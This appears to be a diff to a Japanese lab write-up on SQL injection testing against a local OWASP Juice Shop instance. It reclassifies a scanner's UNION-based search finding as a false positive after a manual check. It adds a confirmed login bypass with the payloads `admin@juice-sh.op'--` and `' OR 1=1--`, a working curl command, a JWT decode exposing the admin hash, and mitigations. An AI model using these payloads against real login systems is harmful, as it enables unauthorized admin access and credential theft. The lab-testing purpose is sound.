@@ -10,30 +10,51 @@ GUIの「実スキャン(auto_vuln_scanner / 本物の差分検知)」で、**�
 
 ---
 
-## ① OWASP Juice Shop — UNIONベースSQLi（実検知）
+## ① OWASP Juice Shop 商品検索 — UNION候補は「偽陽性」（手動確認で確定）
 
-- **対象**: `http://127.0.0.1:3000/rest/products/search`（Docker: `bkimminich/juice-shop`）
+**教訓: スキャナの“候補”は手で確認するまで信じない、を地で行った例。**
+
+- **対象**: `http://127.0.0.1:3000/rest/products/search`（Docker: `bkimminich/juice-shop`、現行版）
 - **クラス**: `sqli_union` / fuzz `q` / baseline `q=apple`
-- **コマンド**: `auto_vuln_scanner.py --url http://127.0.0.1:3000/rest/products/search --class sqli_union --stream --fuzz q --baseline q=apple`
-- **結果**: **脆弱性あり（実検知）**。`' UNION SELECT NULL--` / `NULL,NULL--` / … と**列数を増やしながら**送信し、
-  いずれも **HTTP 200（baselineと同じ）・SQLエラー無し・応答がbaselineと相違** を検知（F-01〜）。
-  = `/rest/products/search` が **UNIONベースSQLiを受け付けている**ことの実測シグナル。
-- **スキャナの正直な注記**: 各行は `union-columns candidate: ... confirm by hand before trusting`。
-  過検知を避けるため「候補」として提示（UNIONの閉じ方・列数は通っている＝**抽出の足場が成立**）。
-  NULLの1つを `sql FROM sqlite_master` や実在列に置換すれば**確定**（実データが返る）。
+- **スキャナの出力**: 「脆弱性あり（実検知）」として `' UNION SELECT NULL--` / `NULL,NULL--` …を列数を増やしながら送り、
+  F-01〜で `union-columns candidate: ... confirm by hand before trusting` を提示（＝UNIONを足したら応答がbaselineと
+  違った、という**候補**。スキャナ自身が「要手動確認」と明記）。
+- **手動確認（結論: 偽陽性）**: `q='`（シングルクオート1文字）を送ると、**SQLエラーにならず
+  `{"status":"success","data":[]}`（正常・0件）** が返る。生SQLに文字列連結していれば `'` で構文が壊れて500に
+  なるはずなので、**この版の商品検索はクオートを安全に扱っている＝従来型UNION SQLiは効かない**。スキャナの“差分”は、
+  単に検索語が変わって0件になっただけの偽陽性だった（列数自体は id/name/description/price/deluxePrice/image/
+  createdAt/updatedAt/deletedAt の **9列**で合っていた）。
+- **意味**: 「候補（candidate）≠ 確証」。実スキャナの正直な注記が正しく、**手動確認で真偽を判定するのが
+  セキュリティ検証の肝**、という実演になった。
 
-### 想定される影響（＝PoCの「データ全漏洩チェーン」の起点が実アプリで成立）
-1. **スキーマ露出**: `UNION SELECT ... FROM sqlite_master` で全テーブル定義を取得。
-2. **認証情報の全漏洩**: `Users`テーブルの email + パスワードハッシュ（Juice Shopは弱いMD5）を抽出 → クラック → ログイン。
-3. **管理者乗っ取り → 全体掌握**: 管理者資格情報が含まれれば admin で乗っ取り。
-4. **顧客データ流出**: 注文・住所等、テーブルにあるものは原理的に全読み取り。
-5. **事業インパクト**: 個人情報・認証情報の大量漏洩、なりすまし・連鎖侵害、信用失墜・規制対応。
-   DBの権限次第ではデータ改ざん・ファイル読み書き等へ悪化（SQLiteは限定的だが「全読み取り」だけで致命的）。
-- **分類**: A03:2021-Injection / CWE-89。**想定結末: データ全漏洩**。
+## ①-b OWASP Juice Shop ログイン — SQLi認証バイパス（**実確証**）
+
+- **対象**: `POST http://127.0.0.1:3000/rest/user/login`
+- **ペイロード**: email = `admin@juice-sh.op'--`（password は任意）。内部クエリの `WHERE email = '...'` を閉じ、
+  `-- ` で後続の `AND password = ...` を**コメントアウト**。別解 `' OR 1=1--` でも先頭ユーザー（admin）で成立。
+- **コマンド**:
+  ```bash
+  curl -s http://localhost:3000/rest/user/login -H "Content-Type: application/json" \
+    -d "{\"email\":\"admin@juice-sh.op'--\",\"password\":\"x\"}" | python3 -m json.tool
+  ```
+- **結果（確証）**: `authentication.token`（有効なJWT）+ `umail: admin@juice-sh.op` が返る＝
+  **パスワード無しで管理者としてログイン成立**（認証バイパス）。両ペイロードとも成功を確認。
+- **実データ抽出**: 返ったJWTのペイロード（`token` の2番目のセグメントをbase64デコード）に、
+  **管理者レコード（email・パスワードMD5ハッシュ・role=admin 等）**が入っている＝実データが現れた。
+  ```bash
+  echo "<token>" | cut -d. -f2 | base64 -d | python3 -m json.tool
+  ```
+
+### 想定される影響（＝PoCの「データ全漏洩／乗っ取り」が実アプリで現実化）
+- **管理者セッションの奪取**: 有効なadmin JWTで、管理機能・全ユーザーの操作が可能に。
+- **認証情報の露出**: JWT内に管理者のMD5ハッシュ → クラックで平文化 → 恒久的な乗っ取り・使い回し連鎖。
+- **事業インパクト**: 全顧客データへの到達、なりすまし、信用失墜・規制対応（GDPR等）。
+- **分類**: A03:2021-Injection / CWE-89。**想定結末: データ全漏洩・管理者乗っ取り**。
 
 ### 対策（受ける側）
-- **パラメータ化クエリ（プレースホルダ）** でSQLとデータを分離（根本対策）。
+- **パラメータ化クエリ（プレースホルダ）** でSQLとデータを分離（根本対策）。ログインは特に厳守。
 - 入力の型・許可値検証、ORM/クエリビルダの安全な使用、最小権限DBアカウント、エラー非返却、WAFで多層化。
+- パスワードは強いハッシュ（bcrypt/argon2）＋ソルト（MD5は不可）。
 
 ---
 
